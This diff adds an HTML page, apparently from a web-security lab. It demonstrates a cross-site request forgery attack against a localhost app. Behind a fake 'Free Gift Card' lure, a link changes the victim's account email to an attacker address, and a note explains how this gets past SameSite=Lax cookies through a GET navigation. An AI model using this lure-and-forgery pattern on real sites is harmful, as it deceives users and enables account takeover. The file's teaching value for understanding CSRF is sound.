@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<!-- attacker_get.html - cross-site GET attack, bypasses SameSite=Lax (top-level navigation) -->
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <title>Free Gift Card</title>
+    <!-- <meta http-equiv="refresh" content="1;url=http://localhost:8000/index.php?email=sekolahcyber%40evil.test"> -->
+    <style>
+        body { font-family: system-ui, sans-serif; max-width: 520px; margin: 60px auto; }
+        .note { background: #fff8e1; border: 1px solid #ffe082; padding: 10px; border-radius: 4px; }
+        code { background: #eee; padding: 2px 4px; }
+    </style>
+</head>
+<body>
+    <h1>Claim your gift card</h1>
+    <p>Loading your reward...</p>
+    <p><a href="http://localhost:8000/index.php?email=sekolahcyber%40evil.test">Continue</a></p>
+
+    <p class="note">
+        Top-level GET navigation: the browser still attaches the <code>Lax</code> session
+        cookie because it is a user-initiated navigation. The vulnerable page accepts
+        <code>GET</code> for a state-changing action, so the email changes.
+    </p>
+
+    <script>
+        // Backup if meta refresh is blocked
+        setTimeout(function () {
+            // window.location.href = 'http://localhost:8000/index.php?email=sekolahcyber%40evil.test';
+        }, 800);
+    </script>
+</body>
+</html>
